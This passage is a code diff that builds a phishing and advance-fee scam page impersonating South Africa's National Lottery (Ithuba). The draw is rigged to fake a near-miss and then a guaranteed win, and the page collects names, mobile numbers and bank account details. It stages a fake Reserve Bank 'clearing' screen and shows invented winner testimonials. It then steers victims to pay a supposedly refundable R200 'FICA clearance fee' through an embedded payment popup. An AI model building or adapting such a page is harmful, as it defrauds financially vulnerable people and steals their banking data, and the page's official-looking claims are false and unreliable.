+    .drawn-ball-yellow {
+      background-image: url('images/p3JJVgf13p0t.png');
+      color: #1a1a1a;
+      animation: popIn 0.4s cubic-bezier(0.34, 1.56, 0.64, 1) forwards;
+    }
+    .drawn-ball-red {
+      background-image: url('images/E2QkavG0zFOQ.png');
+      color: #ffffff;
+      box-shadow: 0 0 16px rgba(227, 6, 19, 0.75);
+      animation: popIn 0.45s cubic-bezier(0.34, 1.56, 0.64, 1) forwards;
+    }
+    @keyframes popIn {
+      0% { transform: scale(0.35); opacity: 0; }
+      75% { transform: scale(1.12); }
+      100% { transform: scale(1); opacity: 1; }
+    }
+
+    /* REAL SOUTH AFRICAN BANK LOGO CARDS */
+    .sa-bank-grid {
+      display: grid;
+      grid-template-columns: repeat(2, 1fr);
+      gap: 9px;
+      margin-bottom: 14px;
+    }
+    .sa-bank-card {
+      background: rgba(255, 255, 255, 0.1);
+      border: 1.5px solid rgba(255, 255, 255, 0.24);
+      border-radius: 12px;
+      padding: 8px 10px;
+      cursor: pointer;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 5px;
+      transition: all 0.16s ease;
+    }
+    .sa-bank-card:hover, .sa-bank-card.active {
+      border-color: #ffe100;
+      background: rgba(255, 225, 0, 0.18);
+      box-shadow: 0 0 0 2px rgba(255, 225, 0, 0.32);
+    }
+    .sa-bank-card img {
+      width: 100%;
+      max-width: 128px;
+      height: 36px;
+      object-fit: contain;
+      border-radius: 6px;
+      display: block;
+    }
+    .sa-bank-card span {
+      font-size: 10.5px;
+      font-weight: 700;
+      color: #fff;
+    }
+
+    /* PENDING BALANCE WALLET HERO ON VSL / INLINE CHECKOUT */
+    .pending-balance-hero {
+      background: linear-gradient(135deg, rgba(0, 0, 0, 0.58) 0%, rgba(45, 30, 2, 0.68) 100%);
+      border: 1.5px solid #ffe100;
+      border-radius: 14px;
+      padding: 13px;
+    }
+    .escrow-progress-track {
+      width: 100%;
+      height: 8px;
+      background: rgba(255, 255, 255, 0.14);
+      border-radius: 999px;
+      overflow: hidden;
+      margin-top: 6px;
+    }
+    .escrow-progress-fill {
+      width: 92%;
+      height: 100%;
+      background: linear-gradient(90deg, #009639 0%, #ffe100 100%);
+      border-radius: 999px;
+    }
+
+    .summary-row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 6px 0;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.12);
+      font-size: 12px;
+    }
+    .summary-row:last-child { border-bottom: none; }
+
+    /* OFFICIAL BOTTOM NAVIGATION BAR FROM layout-h5-DIuAfS9_.css */
+    .bottom-nav {
+      position: fixed;
+      bottom: 0;
+      left: 0;
+      right: 0;
+      height: 68px;
+      border-radius: 24px 24px 0 0;
+      background: rgba(0, 0, 0, 0.48);
+      -webkit-backdrop-filter: blur(16px) saturate(1.2);
+      backdrop-filter: blur(16px) saturate(1.2);
+      box-shadow: inset 1px 1px rgba(255, 255, 255, 0.16), 0 -4px 24px rgba(0, 0, 0, 0.25);
+      display: flex;
+      align-items: center;
+      justify-content: space-around;
+      z-index: 85;
+      padding: 6px 10px;
+    }
+    .nav-item {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 2px;
+      opacity: 0.75;
+    }
+    .nav-item.active { opacity: 1; }
+    .nav-item img { width: 24px; height: 24px; object-fit: contain; }
+    .nav-text { font-size: 10px; color: #fff; font-weight: 500; }
+    .nav-item.active .nav-text { color: #ffe100; font-weight: 700; }
+
+    .countdown-unit {
+      padding: 2px 7px;
+      border-radius: 5px;
+      background: #f5f5f5;
+      color: #1a1a1a;
+      font-size: 12px;
+      font-weight: 800;
+    }
+
+    /* LIVE PAYOUT TOAST */
+    .payout-toast {
+      position: fixed;
+      bottom: 78px;
+      left: 14px;
+      right: 14px;
+      max-width: 360px;
+      background: rgba(20, 20, 20, 0.94);
+      -webkit-backdrop-filter: blur(12px);
+      backdrop-filter: blur(12px);
+      border: 1px solid rgba(255, 225, 0, 0.55);
+      border-radius: 12px;
+      padding: 9px 12px;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      z-index: 95;
+      box-shadow: 0 8px 24px rgba(0,0,0,0.45);
+      transition: all 0.35s ease;
+      transform: translateY(130%);
+      opacity: 0;
+      pointer-events: none;
+    }
+    .payout-toast.show {
+      transform: translateY(0);
+      opacity: 1;
+    }
+    .payout-toast img {
+      width: 68px;
+      height: 24px;
+      object-fit: contain;
+      border-radius: 4px;
+      flex-shrink: 0;
+    }
+
+    /* INLINE CREAPAY / PAYSTACK POPUP MODAL (Matches nationallottery.co.za .chatbot-panel) */
+    .creapay-modal-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.84);
+      -webkit-backdrop-filter: blur(8px);
+      backdrop-filter: blur(8px);
+      z-index: 250;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 12px;
+    }
+    .creapay-modal-container {
+      width: min(440px, calc(100vw - 20px));
+      border-radius: 18px;
+      overflow: hidden;
+      background: #1a1a1a;
+      border: 1.5px solid #ffe100;
+      box-shadow: 0 16px 48px rgba(0, 0, 0, 0.65);
+      display: flex;
+      flex-direction: column;
+    }
+    .creapay-modal-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 11px 14px;
+      background: linear-gradient(90deg, #bf9a08, #8d591a);
+      color: #fff;
+    }
+    .modal-close-icon {
+      width: 32px;
+      height: 32px;
+      border: none;
+      border-radius: 8px;
+      background: rgba(0, 0, 0, 0.28);
+      color: #fff;
+      font-size: 18px;
+      cursor: pointer;
+    }
+    .creapay-iframe-wrapper {
+      width: 100%;
+      height: 490px;
+      background: #ffffff;
+    }
+    .creapay-iframe-wrapper iframe {
+      width: 100%;
+      height: 100%;
+      border: 0;
+      display: block;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- URGENT CLICKBAIT TOP STRIP -->
+  <div class="urgent-strip">
+    UNCLAIMED DIVIDEND POOL: <b>3 PAYOUT SLOTS LEFT</b> • INSTANT PAYSHAP / EFT ACTIVE
+  </div>
+
+  <!-- OFFICIAL nationallottery.co.za HEADER + LIVE PENDING WALLET -->
+  <header class="ithuba-top-header">
+    <img src="images/z6BXVsv3SK8C.png" onerror="this.src='lottery-logo.png'" alt="National Lottery" class="header-logo-img">
+
+    <div class="wallet-pill" id="topWalletPill">
+      <div>
+        <span class="wallet-pill__lbl">Wallet Payout</span>
+        <span id="headerWalletValue" class="wallet-pill__val">R 0.00</span>
+      </div>
+      <span id="headerWalletBadge" class="wallet-pill__status">ELIGIBLE</span>
+    </div>
+  </header>
+
+  <!-- 18+ OFFICIAL VERIFICATION MODAL (Matches nationallottery.co.za .app-error-fallback__card) -->
+  <div id="ageModal" style="position:fixed;inset:0;z-index:120;background:rgba(0,0,0,0.78);backdrop-filter:blur(8px);display:flex;align-items:center;justify-content:center;padding:18px;">
+    <div class="game-list-card" style="max-width:370px;text-align:center;padding:24px 20px;background:rgba(20,14,2,0.9);">
+      <img src="images/z6BXVsv3SK8C.png" alt="Ithuba" style="height:36px;margin:0 auto 10px;object-fit:contain;">
+      <div style="display:inline-block;background:#ff650c;color:#fff;font-size:10px;font-weight:800;padding:3px 10px;border-radius:999px;margin:0 auto 8px;text-transform:uppercase;">
+        18+ South African Residents Only
+      </div>
+      <h2 class="font-urbanist-black" style="font-size:20px;line-height:1.2;color:#ffe100;">
+        UNCLAIMED POWERBALL &amp; LOTTO PAYOUT PORTAL
+      </h2>
+      <p style="font-size:12.5px;color:rgba(255,255,255,0.86);line-height:1.45;margin:8px 0 14px;">
+        Confirm you are <b>18 years or older</b> with an active South African bank account to claim your <b style="color:#ffe100;" class="dynamic-prize-text">R 16,299.00</b> tax-free payout slot.
+      </p>
+      <button onclick="closeAgeModal()" class="ithuba-btn-primary">
+        <span>I AM 18+ — ENTER PORTAL</span>
+      </button>
+      <p style="font-size:10px;color:rgba(255,255,255,0.55);margin-top:10px;">
+        Play Responsibly • National Responsible Gambling Helpline: 0800 006 008
+      </p>
+    </div>
+  </div>
+
+  <!-- MAIN CONTENT CONTAINER -->
+  <main class="app-container">
+
+    <!-- OFFICIAL GAME TABS (.playTypes) -->
+    <div class="playTypes">
+      <div id="tabStep1" class="type type-select">1. Eligibility</div>
+      <div id="tabStep2" class="type">2. Live Draw</div>
+      <div id="tabStep3" class="type">3. Instant Payout</div>
+    </div>
+
+    <!-- =========================================================
+         STEP 1: CLICKBAIT HERO + 3-QUESTION ELIGIBILITY CHECK
+         ========================================================= -->
+    <div id="step-quiz">
+
+      <!-- Official GameListCard Hero -->
+      <article class="game-list-card">
+        <div style="display:flex;align-items:center;justify-content:space-between;">
+          <img src="images/6MLqicqqoPpT.png" alt="PowerBall" style="height:32px;object-fit:contain;">
+          <div style="display:flex;align-items:center;gap:4px;">
+            <span style="font-size:11px;color:rgba(255,255,255,0.8);">Closes in:</span>
+            <span class="countdown-unit">00h</span>
+            <span class="countdown-unit">14m</span>
+          </div>
+        </div>
+
+        <div style="border-top:1px solid rgba(255,255,255,0.14);padding-top:8px;">
+          <div style="font-size:11px;color:#ffe100;font-weight:800;text-transform:uppercase;letter-spacing:0.5px;">
+            OFFICIAL UNCLAIMED DIVIDEND AUDIT
+          </div>
+          <h1 class="font-urbanist-black" style="font-size:18px;line-height:1.22;margin-top:3px;">
+            DID YOU USE CAPITEC, FNB, ABSA OR TYMEBANK IN 2025/2026?
+          </h1>
+          <p style="font-size:12px;color:rgba(255,255,255,0.84);line-height:1.45;margin-top:5px;">
+            Answer 3 quick verification questions to unlock your <b>2 Free PowerBall Spins</b> and claim <b style="color:#ffe100;" class="dynamic-prize-text">R 16,299.00</b> directly to your bank account.
+          </p>
+        </div>
+      </article>
+
+      <!-- Quiz Card -->
+      <section class="game-list-card">
+        <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:4px;">
+          <span style="font-size:11px;font-weight:800;color:#ffe100;text-transform:uppercase;">FICA &amp; RICA VERIFICATION</span>
+          <span id="qBadge" style="background:#ff650c;color:#fff;font-size:10px;font-weight:800;padding:2px 8px;border-radius:999px;">Question 1 of 3</span>
+        </div>
+
+        <!-- Question 1 -->
+        <div id="qBox1">
+          <h3 class="font-urbanist-bold" style="font-size:16px;line-height:1.3;margin-bottom:10px;">
+            1. Do you have an active South African bank account capable of receiving Instant PayShap / EFT payouts?
+          </h3>
+          <button class="pm-option" onclick="nextQuestion(1)">
+            <div class="pm-option__left">
+              <span class="pm-radio-dot"></span>
+              <span class="pm-option__text">Yes — Capitec, FNB, TymeBank or Standard Bank</span>
+            </div>
+            <span class="pm-option__badge">Instant</span>
+          </button>
+          <button class="pm-option" onclick="nextQuestion(1)">
+            <div class="pm-option__left">
+              <span class="pm-radio-dot"></span>
+              <span class="pm-option__text">Yes — ABSA, Nedbank, African Bank or Discovery</span>
+            </div>
+            <span class="pm-option__badge">Instant</span>
+          </button>
+        </div>
+
+        <!-- Question 2 -->
+        <div id="qBox2" class="hidden">
+          <h3 class="font-urbanist-bold" style="font-size:16px;line-height:1.3;margin-bottom:10px;">
+            2. Have you ever bought Lotto/PowerBall tickets or airtime vouchers using your cellphone number?
+          </h3>
+          <button class="pm-option" onclick="nextQuestion(2)">
+            <div class="pm-option__left">
+              <span class="pm-radio-dot"></span>
+              <span class="pm-option__text">Yes — Via my Banking App or Cellphone</span>
+            </div>
+            <span class="pm-option__badge">Eligible</span>
+          </button>
+          <button class="pm-option" onclick="nextQuestion(2)">
+            <div class="pm-option__left">
+              <span class="pm-radio-dot"></span>
+              <span class="pm-option__text">Yes — At retail stores / first time claiming online</span>
+            </div>
+            <span class="pm-option__badge">Eligible</span>
+          </button>
+        </div>
+
+        <!-- Question 3 -->
+        <div id="qBox3" class="hidden">
+          <h3 class="font-urbanist-bold" style="font-size:16px;line-height:1.3;margin-bottom:10px;">
+            3. If <span style="color:#ffe100;" class="dynamic-prize-text">R 16,299.00</span> is credited to your account today, what is your primary priority?
+          </h3>
+          <button class="pm-option" onclick="nextQuestion(3)">
+            <div class="pm-option__left">
+              <span class="pm-radio-dot"></span>
+              <span class="pm-option__text">Pay off bills, loans &amp; household expenses</span>
+            </div>
+            <span class="pm-option__badge">Select</span>
+          </button>
+          <button class="pm-option" onclick="nextQuestion(3)">
+            <div class="pm-option__left">
+              <span class="pm-radio-dot"></span>
+              <span class="pm-option__text">Buy groceries, electricity &amp; support my family</span>
+            </div>
+            <span class="pm-option__badge">Select</span>
+          </button>
+          <button class="pm-option" onclick="nextQuestion(3)">
+            <div class="pm-option__left">
+              <span class="pm-radio-dot"></span>
+              <span class="pm-option__text">Savings, school fees or local business</span>
+            </div>
+            <span class="pm-option__badge">Select</span>
+          </button>
+        </div>
+      </section>
+    </div>
+
+    <!-- =========================================================
+         STEP 2: PLAYER REGISTRATION & OFFICIAL GAME CARD SELECTION
+         ========================================================= -->
+    <div id="step-register" class="hidden">
+      <section class="game-list-card">
+        <div style="display:flex;justify-content:space-between;align-items:center;">
+          <span style="font-size:11px;font-weight:800;color:#ffe100;text-transform:uppercase;">STEP 2: RICA BENEFICIARY REGISTRATION</span>
+          <span style="background:#ff650c;color:#fff;font-size:10px;font-weight:800;padding:2px 8px;border-radius:999px;">2 Free Spins Ready</span>
+        </div>
+
+        <p style="font-size:12px;color:rgba(255,255,255,0.85);">
+          Enter your name and South African mobile number, then tap the official draw pool you wish to enter:
+        </p>
+
+        <div>
+          <label class="w-field-label">Full Name (As registered on your SA Bank Account)</label>
+          <input id="inpName" type="text" class="w-field" placeholder="e.g. Thabo Mokoena" oninput="validateReg()">
+
+          <label class="w-field-label">South African Mobile Number (For SMS Payout Alert)</label>
+          <input id="inpPhone" type="tel" inputmode="tel" class="w-field" placeholder="e.g. 071 234 5678" oninput="validateReg()">
+        </div>
+
+        <label class="w-field-label" style="margin-bottom:8px;">Select Official Draw Pool (Tap to select):</label>
+        <div id="officialGamesList" style="display:flex;flex-direction:column;gap:8px;margin-bottom:12px;">
+          <!-- Rendered with real lotto_logo.png, powerball_logo.png, dailylotto_logo.png -->
+        </div>
+
+        <button id="btnStartDraw" disabled="" onclick="goToDrawStep()" class="ithuba-btn-primary">
+          <span>UNLOCK MY 2 FREE POWERBALL SPINS →</span>
+        </button>
+      </section>
+    </div>
+
+    <!-- =========================================================
+         STEP 3: OFFICIAL 5-BALL DRAW (NEAR-MISS -> GUARANTEED HIT)
+         ========================================================= -->
+    <div id="step-draw" class="hidden">
+      <section class="game-list-card">
+        <div style="display:flex;align-items:center;justify-content:space-between;">
+          <img id="drawPoolLogo" src="images/6MLqicqqoPpT.png" alt="Game" style="height:30px;object-fit:contain;">
+          <span id="spinsRemainingBadge" style="background:#ff650c;color:#fff;font-size:11px;font-weight:800;padding:3px 10px;border-radius:999px;">
+            2 Free Spins Left
+          </span>
+        </div>
+
+        <div style="text-align:center;margin-top:4px;">
+          <p id="drawHeadline" class="font-urbanist-bold" style="font-size:15px;color:#ffe100;">
+            Pick 1 Lucky Number (01 – 15) to Start the Official 5-Ball Draw
+          </p>
+
+          <!-- 5 Drawn Balls Row -->
+          <div id="drawnBallsRow" class="drawn-balls-row">
+            <!-- 5 Balls -->
+          </div>
+
+          <p id="drawSubStatus" style="font-size:11.5px;color:rgba(255,255,255,0.82);">
+            If your number matches the 5th Red PowerBall, you win an instant <b style="color:#ffe100;" class="dynamic-prize-text">R 16,299.00</b> cash payout!
+          </p>
+        </div>
+
+        <!-- NEAR-MISS SECOND CHANCE BANNER (Appears after Attempt 1 misses by 1 digit!) -->
+        <div id="nearMissAlert" class="hidden" style="background:rgba(227,6,19,0.28);border:1.5px solid #ffe100;border-radius:12px;padding:12px;text-align:left;">
+          <div style="font-size:11px;font-weight:900;color:#ffe100;text-transform:uppercase;">
+            SO CLOSE — MISSED BY JUST 1 NUMBER!
+          </div>
+          <p style="font-size:12.5px;color:#fff;margin-top:4px;line-height:1.4;">
+            PowerBall #5 landed on <b id="nmBallDrawn" style="color:#ffe100;">08</b> and you picked <b id="nmBallPicked" style="color:#ffe100;">07</b>! Your RICA mobile number unlocked <b>1 FINAL SECOND-CHANCE BONUS SPIN</b>. Tap your lucky number below now!
+          </p>
+        </div>
+
+        <!-- Official Circular Number Grid (.number-grid & .lotto-number) -->
+        <div id="numberBoardWrap">
+          <div id="numberGrid" class="number-grid">
+            <!-- 01 to 15 -->
+          </div>
+        </div>
+
+        <!-- WINNER CONFIRMATION BOX (Appears on 2nd spin match!) -->
+        <div id="winConfirmBox" class="hidden" style="background:rgba(0,150,57,0.28);border:2px solid #ffe100;border-radius:14px;padding:16px;text-align:center;">
+          <div style="display:inline-block;background:#ffe100;color:#1a1a1a;font-size:10px;font-weight:900;padding:3px 10px;border-radius:999px;text-transform:uppercase;">
+            OFFICIAL POWERBALL MATCH CONFIRMED
+          </div>
+          <h3 class="font-urbanist-black" style="font-size:20px;color:#fff;margin-top:8px;">
+            CONGRATULATIONS, <span id="winUserName">WINNER</span>!
+          </h3>
+          <p style="font-size:12px;color:rgba(255,255,255,0.9);margin-top:3px;">
+            Your PowerBall <b id="winBallNumber" style="color:#ffe100;">#07</b> matched! Your pending payout has been credited to your wallet:
+          </p>
+          <div class="font-urbanist-black dynamic-prize-text" style="font-size:32px;color:#ffe100;margin:8px 0;">
+            R 16,299.00
+          </div>
+          <button onclick="goToBankSelection()" class="ithuba-btn-primary">
+            <span>SELECT MY SA BANK FOR INSTANT EFT →</span>
+          </button>
+        </div>
+      </section>
+    </div>
+
+    <!-- =========================================================
+         STEP 4: REAL SOUTH AFRICAN BANK LOGOS + ACCOUNT INPUT
+         ========================================================= -->
+    <div id="step-bank" class="hidden">
+      <section class="game-list-card">
+        <div style="display:flex;justify-content:space-between;align-items:center;">
+          <span style="font-size:11px;font-weight:800;color:#ffe100;text-transform:uppercase;">STEP 3: BANK PAYOUT ROUTING</span>
+          <span class="dynamic-prize-text" style="background:#009639;color:#fff;font-size:11px;font-weight:800;padding:2px 9px;border-radius:999px;">R 16,299.00</span>
+        </div>
+
+        <h3 class="font-urbanist-bold" style="font-size:17px;">
+          Select your South African Bank for Instant PayShap / RTC Deposit:
+        </h3>
+
+        <!-- REAL SOUTH AFRICAN BANK LOGOS GRID -->
+        <div id="realBanksGrid" class="sa-bank-grid">
+          <!-- Populated by JS with real SVG bank logos -->
+        </div>
+
+        <label class="w-field-label">Account Holder Full Name</label>
+        <input id="inpAccountHolder" type="text" class="w-field" oninput="validateBankStep()">
+
+        <label class="w-field-label">Bank Account Number (or Capitec Cellphone Account)</label>
+        <input id="inpAccountNum" type="text" inputmode="numeric" class="w-field" placeholder="e.g. 1482930411" oninput="validateBankStep()">
+
+        <button id="btnVerifyBank" disabled="" onclick="startBankVerification()" class="ithuba-btn-primary">
+          <span>VERIFY BANK ACCOUNT &amp; PREPARE PAYOUT →</span>
+        </button>
+      </section>
+    </div>
+
+    <!-- =========================================================
+         STEP 5: SARB / FICA REAL-TIME CLEARING
+         ========================================================= -->
+    <div id="step-clearing" class="hidden">
+      <section class="game-list-card" style="text-align:center;padding:24px 16px;">
+        <div style="width:48px;height:48px;border:4px solid rgba(255,255,255,0.2);border-top-color:#ffe100;border-radius:50%;margin:0 auto 12px;animation:spin 0.8s linear infinite;"></div>
+        <style>@keyframes spin { to { transform: rotate(360deg); } }</style>
+        <h3 class="font-urbanist-black" style="font-size:17px;color:#ffe100;">
+          CONNECTING TO SOUTH AFRICAN RESERVE BANK (SARB)
+        </h3>
+        <p id="clearingStatusLine" style="font-size:12px;color:rgba(255,255,255,0.85);margin-top:4px;">
+          Verifying banking details...
+        </p>
+        <div id="clearingStepsBox" style="margin-top:14px;text-align:left;background:rgba(0,0,0,0.35);border-radius:12px;padding:12px;font-size:11.5px;line-height:1.8;color:#6ee7a0;">
+        </div>
+      </section>
+    </div>
+
+    <!-- =========================================================
+         STEP 6: EFT NOTICE DIALOG (PRE-VSL APPROVAL SCREEN)
+         ========================================================= -->
+    <div id="step-approved" class="hidden">
+      <section class="game-list-card" style="text-align:center;">
+        <div style="display:inline-block;background:#009639;color:#fff;font-size:10px;font-weight:800;padding:3px 10px;border-radius:999px;margin:0 auto;text-transform:uppercase;">
+          ✓ SARB &amp; FICA ACCOUNT VERIFIED
+        </div>
+
+        <h2 class="font-urbanist-black" style="font-size:20px;color:#ffe100;margin-top:6px;">
+          PAYOUT APPROVED FOR RELEASE
+        </h2>
+
+        <!-- Selected Bank Card Preview -->
+        <div style="background:rgba(255,255,255,0.1);border:1px solid rgba(255,225,0,0.45);border-radius:12px;padding:12px;display:flex;align-items:center;justify-content:space-between;gap:10px;text-align:left;">
+          <div style="display:flex;align-items:center;gap:10px;">
+            <img id="apprBankLogo" src="images/fdpbGSQIwqTZ.svg" alt="Bank" style="width:92px;height:30px;object-fit:contain;border-radius:5px;">
+            <div>
+              <div id="apprBankTitle" style="font-size:12px;font-weight:800;color:#fff;">Capitec Bank</div>
+              <div id="apprAccMask" style="font-size:11px;color:rgba(255,255,255,0.75);">Acct: •••• 4829</div>
+            </div>
+          </div>
+          <div style="text-align:right;">
+            <div style="font-size:9px;color:rgba(255,255,255,0.7);text-transform:uppercase;">Net Amount</div>
+            <div class="font-urbanist-black dynamic-prize-text" style="font-size:16px;color:#ffe100;">R 16,299.00</div>
+          </div>
+        </div>
+
+        <div style="background:rgba(255,101,12,0.22);border:1px solid #ff650c;border-radius:12px;padding:12px;text-align:left;">
+          <div style="font-size:11.5px;font-weight:800;color:#ffe100;text-transform:uppercase;">
+            FINAL STEP TO RELEASE YOUR <span class="dynamic-prize-text">R 16,299.00</span>:
+          </div>
+          <p style="font-size:12px;color:rgba(255,255,255,0.9);margin-top:4px;line-height:1.45;">
+            Watch the brief <b>official payout instruction video</b> on the next screen to authorize and release your <b class="dynamic-prize-text" style="color:#ffe100;">R 16,299.00</b> transfer immediately.
+          </p>
+        </div>
+
+        <button onclick="openVslStep()" class="ithuba-btn-primary">
+          <span>▶ WATCH PAYOUT BRIEFING TO RECEIVE NOW</span>
+        </button>
+      </section>
+    </div>
+
+    <!-- =========================================================
+         STEP 7: VSL BROADCAST + PENDING BALANCE + DIRECT INLINE API POPUP PAYMENT
+         ========================================================= -->
+    <div id="step-vsl" class="hidden">
+
+      <!-- Pending Payout Balance + Urgency Timer + Selected Bank Logo Card -->
+      <section class="game-list-card" style="padding:13px 14px;">
+        <div class="pending-balance-hero">
+          <div style="display:flex;align-items:center;justify-content:space-between;gap:6px;">
+            <span style="background:rgba(255,101,12,0.25);border:1px solid #ff650c;color:#ffe100;font-size:9.5px;font-weight:800;padding:2px 8px;border-radius:999px;text-transform:uppercase;">
+              ⏳ PENDING FICA RELEASE
+            </span>
+            <div style="display:flex;align-items:center;gap:5px;">
+              <span style="font-size:10px;color:rgba(255,255,255,0.8);">Expires in:</span>
+              <span id="vslCountdown" class="countdown-unit" style="background:#e30613;color:#fff;">04:59</span>
+            </div>
+          </div>
+
+          <div style="display:flex;align-items:center;justify-content:space-between;margin-top:10px;">
+            <div>
+              <div style="font-size:10px;color:rgba(255,255,255,0.75);text-transform:uppercase;font-weight:700;">Pending Wallet Payout</div>
+              <div class="font-urbanist-black dynamic-prize-text" style="font-size:28px;color:#ffe100;line-height:1.1;">R 16,299.00</div>
+            </div>
+            <div style="text-align:right;">
+              <img id="vslBankLogo" src="images/fdpbGSQIwqTZ.svg" alt="Bank" style="width:90px;height:28px;object-fit:contain;border-radius:5px;margin-left:auto;">
+              <div id="vslBeneficiaryText" style="font-size:10.5px;font-weight:700;color:#fff;margin-top:2px;">Verified Beneficiary</div>
+            </div>
+          </div>
+
+          <div style="display:flex;justify-content:space-between;font-size:10.5px;font-weight:700;margin-top:8px;color:#6ee7a0;">
+            <span>⚡ PayShap / RTC Transfer: 92% Complete (Awaiting R200 Release)</span>
+            <span>92%</span>
+          </div>
+          <div class="escrow-progress-track">
+            <div class="escrow-progress-fill"></div>
+          </div>
+        </div>
+      </section>
+
+      <!-- VSL Player Card -->
+      <section class="game-list-card" style="padding:12px;">
+        <div style="display:flex;justify-content:space-between;align-items:center;">
+          <span style="font-size:11px;font-weight:800;color:#ffe100;text-transform:uppercase;">OFFICIAL ITHUBA PAYOUT BRIEFING</span>
+          <span style="font-size:10.5px;color:rgba(255,255,255,0.8);">3,542 watching</span>
+        </div>
+
+        <div style="background:#000;border-radius:12px;overflow:hidden;min-height:220px;">
+          <div id="vturbContainer"></div>
+        </div>
+      </section>
+
+      <!-- Verified SA Winners with Real Bank Logos -->
+      <section class="game-list-card">
+        <div style="display:flex;justify-content:space-between;align-items:center;">
+          <span class="font-urbanist-bold" style="font-size:14px;color:#ffe100;">RECENT VERIFIED PAYOUTS TODAY</span>
+          <span style="font-size:10px;color:#6ee7a0;font-weight:700;">✓ Live SARB Feed</span>
+        </div>
+        <div id="verifiedWinnersList" style="display:flex;flex-direction:column;gap:10px;">
+          <!-- Rendered with real bank logos -->
+        </div>
+      </section>
+
+    </div>
+
+    <!-- =========================================================
+         STEP 8: IN-PAGE PAYMENT APPROVED CONFIRMATION (NO REDIRECT)
+         ========================================================= -->
+    <div id="step-paid-success" class="hidden">
+      <section class="game-list-card" style="text-align:center;padding:24px 18px;">
+        <div style="display:inline-block;background:#009639;color:#fff;font-size:11px;font-weight:800;padding:4px 12px;border-radius:999px;margin:0 auto;">
+          ✓ FICA CLEARANCE COMPLETED
+        </div>
+        <h2 class="font-urbanist-black" style="font-size:22px;color:#ffe100;margin-top:8px;">
+          YOUR R 16,499.00 ZAR PAYOUT IS DISPATCHED!
+        </h2>
+        <p style="font-size:12.5px;color:rgba(255,255,255,0.9);margin-top:6px;line-height:1.5;">
+          Your R 200.00 clearance fee has been verified and reimbursed. Your full net payout of <b style="color:#ffe100;">R 16,499.00 ZAR</b> is now clearing to your bank account via SARB Real-Time Clearing.
+        </p>
+      </section>
+    </div>
+
+  </main>
+
+  <!-- LIVE PAYOUT TOAST WITH REAL BANK LOGO -->
+  <div id="liveToast" class="payout-toast">
+    <img id="toastBankLogo" src="images/fdpbGSQIwqTZ.svg" alt="Bank">
+    <div style="font-size:11px;line-height:1.3;">
+      <div id="toastUser" style="font-weight:800;color:#ffe100;">Sipho Dlamini (Soweto)</div>
+      <div id="toastMsg" style="color:#fff;">Received <b>R 16,299.00</b> via Instant PayShap</div>
+    </div>
+  </div>
+
+  <!-- INLINE CREAPAY / PAYSTACK LIGHTBOX POPUP MODAL (ZERO REDIRECT FALLBACK) -->
+  <div class="creapay-modal-overlay" id="creaPayModal" style="display:none;" onclick="handleModalBackdropClick(event)">
+    <div class="creapay-modal-container" onclick="event.stopPropagation()">
+      <div class="creapay-modal-header">
+        <div>
+          <div style="font-size:13px;font-weight:800;">Ithuba &amp; SARB Instant Settlement</div>
+          <div style="font-size:10px;opacity:0.9;">Pay R 200.00 (100% Refunded) to Release R 16,499.00 ZAR</div>
+        </div>
+        <button type="button" class="modal-close-icon" onclick="closeInlineModal()">×</button>
+      </div>
+      <div id="modalIframeLoader" style="padding:14px;text-align:center;font-size:12px;color:#ffe100;background:#111;">
+        Connecting to Secure Paystack / SARB Switch...
+      </div>
+      <div class="creapay-iframe-wrapper">
+        <iframe id="creaPayFrame" src="about:blank" allow="payment; camera; microphone"></iframe>
+      </div>
+    </div>
+  </div>
+
+  <!-- OFFICIAL FROSTED BOTTOM NAVIGATION BAR FROM nationallottery.co.za -->
+  <nav class="bottom-nav">
+    <div class="nav-item active">
+      <img src="images/6iZ8WGNO78Xs.png" alt="Home">
+      <span class="nav-text">Home</span>
+    </div>
+    <div class="nav-item">
+      <img src="images/Dz141JBjUdaK.png" alt="Games">
+      <span class="nav-text">Play Now</span>
+    </div>
+    <div class="nav-item">
+      <img src="images/arioD6GN7jw7.png" alt="Results">
+      <span class="nav-text">Results</span>
+    </div>
+    <div class="nav-item">
+      <img src="images/LaACsO6aDzby.png" alt="Wallet">
+      <span class="nav-text">Payouts</span>
+    </div>
+  </nav>
+
+  <!-- UNIFIED FUNNEL + DIRECT API INLINE PAYMENT SCRIPT -->
+  <script>
+    const STATE = {
+      prizeAmount: 16299,
+      prizeLabel: "R 16,299.00",
+      feeAmount: 200,
+      feeLabel: "R 200.00",
+      voucherRef: "ZA-ITH-2026-" + Math.floor(100000 + Math.random() * 900000),
+      name: "",
+      phone: "",
+      selectedGameIdx: 0,
+      spinsLeft: 2,
+      pickedNum: null,
+      bankName: "Capitec Bank",
+      bankLogo: "images/banks/capitec.svg",
+      accountHolder: "",
+      accountNumber: ""
+    };
+
+    const OFFICIAL_GAMES = [
+      { name: "POWERBALL PLUS", logo: "images/ithuba/powerball_logo.png", pool: "R 150,000,000" },
+      { name: "LOTTO PLUS 1", logo: "images/ithuba/lotto_logo.png", pool: "R 60,000,000" },
+      { name: "DAILY LOTTO", logo: "images/ithuba/dailylotto_logo.png", pool: "R 15,000,000" }
+    ];
+
+    const SA_BANKS = [
+      { name: "Capitec Bank", logo: "images/banks/capitec.svg" },
+      { name: "FNB", logo: "images/banks/fnb.svg" },
+      { name: "Standard Bank", logo: "images/banks/standard_bank.svg" },
+      { name: "ABSA Bank", logo: "images/banks/absa.svg" },
+      { name: "Nedbank", logo: "images/banks/nedbank.svg" },
+      { name: "TymeBank", logo: "images/banks/tymebank.svg" },
+      { name: "African Bank", logo: "images/banks/african_bank.svg" },
+      { name: "Discovery Bank", logo: "images/banks/discovery_bank.svg" }
+    ];
+
+    const WINNER_REVIEWS = [
+      { name: "Thandi Ngwenya", city: "Johannesburg", bank: "Capitec Bank", logo: "images/banks/capitec.svg", time: "12m ago", text: "Paid the R97 refundable FICA clearance fee right here on the popup and within 4 minutes my Capitec app notified me: R16,396.00 deposited! Thank you Ithuba!" },
